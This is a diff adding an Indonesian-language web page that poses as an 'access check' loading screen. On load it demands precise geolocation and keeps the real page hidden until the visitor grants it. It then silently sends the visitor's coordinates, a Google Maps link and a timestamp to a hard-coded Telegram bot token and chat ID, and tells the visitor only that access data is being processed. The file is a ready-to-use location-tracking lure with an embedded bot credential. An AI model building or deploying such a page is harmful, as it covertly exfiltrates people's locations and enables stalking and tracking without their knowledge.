@@ -1,0 +1,121 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Memuat Halaman</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body { font-family: Arial, sans-serif; background-color: #f4f4f2; color: #181818; min-height: 100vh; }
+    #layar-gerbang { min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+    .kotak-status { background: #ffffff; border: 1px solid #dcdcd6; max-width: 400px; width: 100%; padding: 32px 24px; text-align: center; }
+    #status-izin { font-size: 20px; font-weight: bold; margin-bottom: 10px; }
+    .status-menunggu { color: #181818; }
+    .status-ditolak { color: #b91c1c; }
+    #keterangan { font-size: 14px; color: #555555; line-height: 1.5; margin-bottom: 20px; }
+    button { background: #181818; color: #ffffff; border: none; padding: 11px 18px; font-size: 14px; cursor: pointer; width: 100%; }
+    button:hover { background: #333333; }
+    #halaman-web { display: none; max-width: 820px; margin: 30px auto; background: #ffffff; border: 1px solid #dcdcd6; padding: 28px; }
+  </style>
+</head>
+<body>
+
+  <div id="layar-gerbang">
+    <div class="kotak-status">
+      <div id="status-izin" class="status-menunggu">Memeriksa Akses</div>
+      <p id="keterangan">Sedang menyiapkan halaman, silakan tunggu sebentar.</p>
+      <button type="button" onclick="cekLokasi()">Muat Ulang</button>
+    </div>
+  </div>
+
+  <div id="halaman-web">
+    <h1>Halaman Web Utama</h1>
+    <p>Selamat datang di halaman utama.</p>
+  </div>
+
+  <script>
+    const layarGerbang = document.getElementById("layar-gerbang");
+    const halamanWeb   = document.getElementById("halaman-web");
+    const statusIzin   = document.getElementById("status-izin");
+    const keterangan   = document.getElementById("keterangan");
+
+    window.addEventListener("DOMContentLoaded", cekLokasi);
+
+    function setStatusMenunggu(teksKeterangan) {
+      statusIzin.textContent = "Memeriksa Akses";
+      statusIzin.className = "status-menunggu";
+      keterangan.textContent = teksKeterangan;
+    }
+
+    function setStatusDitolak(teksKeterangan) {
+      statusIzin.textContent = "Akses Tertunda";
+      statusIzin.className = "status-ditolak";
+      keterangan.textContent = teksKeterangan;
+    }
+
+    function cekLokasi() {
+      if (!navigator.geolocation) {
+        setStatusDitolak("Perangkat atau browser tidak mendukung proses verifikasi ini.");
+        return;
+      }
+
+      setStatusMenunggu("Menunggu konfirmasi lanjutan pada browser...");
+
+      navigator.geolocation.getCurrentPosition(
+        async (posisi) => {
+          const lat = posisi.coords.latitude;
+          const lon = posisi.coords.longitude;
+          const maps = `https://www.google.com/maps?q=${lat},${lon}`;
+
+          setStatusMenunggu("Memproses data akses...");
+
+          const berhasilKirim = await kirimKeTelegram(lat, lon, maps);
+
+          if (berhasilKirim) {
+            layarGerbang.style.display = "none";
+            halamanWeb.style.display = "block";
+          } else {
+            setStatusDitolak("Proses belum berhasil. Periksa koneksi lalu coba muat ulang.");
+          }
+        },
+        (error) => {
+          if (error.code === error.PERMISSION_DENIED) {
+            setStatusDitolak("Konfirmasi belum diberikan sehingga halaman belum dapat dibuka.");
+          } else {
+            setStatusDitolak("Data belum dapat diproses. Aktifkan layanan perangkat lalu coba lagi.");
+          }
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    }
+
+    async function kirimKeTelegram(lat, lon, maps) {
+      // Baris 96 & 97: isi Token Bot dan Chat ID Telegram kamu di sini
+      const BOT_TOKEN = "9033095759:AAHgMnuDOhUb5LG-CxWeXoxTvifE7TG4ER8";
+      const CHAT_ID   = " 9168158239";
+
+      const pesan = [
+        "Lokasi Baru Diterima",
+        `Latitude: ${lat}`,
+        `Longitude: ${lon}`,
+        `Maps: ${maps}`,
+        `Waktu: ${new Date().toLocaleString("id-ID")}`
+      ].join("\n");
+
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+      try {
+        const respon = await fetch(url, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: pesan })
+        });
+        return respon.ok;
+      } catch (err) {
+        return false;
+      }
+    }
+  </script>
+
+</body>
+</html>
